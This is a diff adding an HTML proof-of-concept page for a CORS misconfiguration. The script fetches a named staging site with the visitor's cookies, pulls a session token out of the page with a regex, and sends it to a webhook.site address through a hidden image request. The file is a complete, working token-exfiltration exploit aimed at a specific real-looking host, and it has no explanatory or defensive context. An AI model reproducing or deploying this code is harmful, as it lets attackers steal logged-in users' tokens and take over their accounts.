@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html>
+  <body>
+    <h1>CORS PoC (img exfil)</h1>
+    <script>
+      // Fetch the page (victim must be logged in in the same browser)
+      fetch("https://app.stg01.sealdocs.com/", { credentials: "include" })
+        .then(res => res.text())
+        .then(html => {
+          // More flexible token regex (adjust if needed)
+          const match = html.match(/'token'\s*:\s*'([A-Za-z0-9\-\._]+)'/i);
+          if (match) {
+            const token = match[1];
+            console.log("Extracted token:", token);
+
+            // Exfiltrate via image GET (no CORS required for the image request)
+            const webhook = "https://webhook.site/aec17e09-19e5-4678-bcca-4cb04471926c";
+            const url = webhook + "?token=" + encodeURIComponent(token);
+
+            const img = new Image();
+            img.src = url;
+
+            // Optionally hide the image so it doesn't render a broken icon
+            img.style.display = "none";
+            document.body.appendChild(img);
+          } else {
+            console.log("No token found in response");
+          }
+        })
+        .catch(err => console.error("Request failed:", err));
+    </script>
+  </body>
+</html>
